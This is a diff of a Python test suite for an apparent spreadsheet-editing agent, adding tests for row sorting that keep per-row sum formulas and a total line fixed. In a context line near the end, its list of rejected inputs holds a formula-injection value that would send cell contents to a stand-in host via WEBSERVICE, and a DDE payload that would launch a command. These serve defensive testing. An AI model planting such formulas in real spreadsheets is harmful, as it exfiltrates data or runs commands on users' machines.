@@ -123,6 +123,13 @@ three = dict(two_); three["xl/worksheets/sheet1.xml"] = ws((s("A1", 0), s("B1", 
 hand("Balance.xlsx", pack(three)); r, z = change("Balance.xlsx", {"after": 3, "add": [5, None], "sheet": "Costs"}); g = seen(z)
 assert g["B3"] == ("7", "B2+A3", None) and [g["B%d" % i][1] for i in range(4, 7)] == ["B3+A4", "B4+A5", "B5+A6"] and g["A7"][0] == "105.0", g
 r, z = change("Balance.xlsx", {"after": 5, "add": [[1], [2]], "sheet": "Costs"}); g = seen(z); assert [g["B%d" % i][1] for i in (6, 7)] == ["B5+A6", "B6+A7"] and g["A8"][:2] == ("103.0", "SUM(A2:A7)"), g
+# Sorted: whole rows, each with its own sum; the total below stays. Blank ones go last.
+made = json.loads(M.MakeFileAgent().perform(kind="excel", name="Sort", rows=[["Who", "A", "B", "Sum", "Day"], ["pear", 3, 1, "=B2+C2", "2026-03-01"], ["Apple", 1, 1, "=SUM(B3:C3)", "2026-01-01"], [None, 9, 9, "=B4+C4", None], ["fig", 2, 5, "=B5+C5", "2026-02-01"], ["Total", "=SUM(B2:B5)", None, "=SUM(D2:D5)", None]]))["made"]
+r, z = change(made, {"sort": "A", "rows": "2:5"}); g = seen(z)
+assert [g.get("A%d" % i, ("", ""))[0] for i in range(2, 7)] == ["Apple", "fig", "pear", "", "Total"] and [g["D%d" % i][:2] for i in range(2, 7)] == [("2.0", "SUM(B2:C2)"), ("7.0", "B3+C3"), ("4.0", "B4+C4"), ("18.0", "B5+C5"), ("31.0", "SUM(D2:D5)")], (g, r)
+r, z = change(made, {"after": 5, "add": ["Kiwi", 7, 7, None, "2026-04-01"]}, {"sort": "E", "rows": "2:5", "down": True}); g = seen(z); assert [g.get("A%d" % i, ("",))[0] for i in range(2, 8)] == ["pear", "fig", "Apple", "", "Kiwi", "Total"], g
+for bad in ({"sort": "A"}, {"sort": "2", "rows": "2:5"}): assert change(made, bad)[0]["status"] == "error"
+assert "balance" in change("Balance.xlsx", {"sort": "A", "rows": "2:5", "sheet": "Costs"})[0]["message"] and "notes" in change("Budget.xlsx", {"sort": "A", "rows": "2:4", "sheet": "Costs"})[0]["message"]
 # Words in a table, spelled right.
 r, z = change("Budget.xlsx", {"find": "Teh bill", "replace": "The bill"}, {"find": "Septemb", "replace": "Sept"}); assert "<t>The bill</t>" in z.read("xl/sharedStrings.xml").decode() and seen(z)["A3"][0] == "Septer", r
 for bad in ({"cell": "B2", "to": '=WEBSERVICE("http://x.example/"&A1)', "sheet": "Costs"}, {"cell": "B2", "to": "=cmd|' /c calc'!A1", "sheet": "Costs"}, {"cell": "B2", "to": 1}, {"cell": "nope", "to": 1, "sheet": "Costs"}, {"find": "Nowhere", "replace": "x"}, {"after": "last", "add": ["x"], "sheet": "Costs"}, {}):
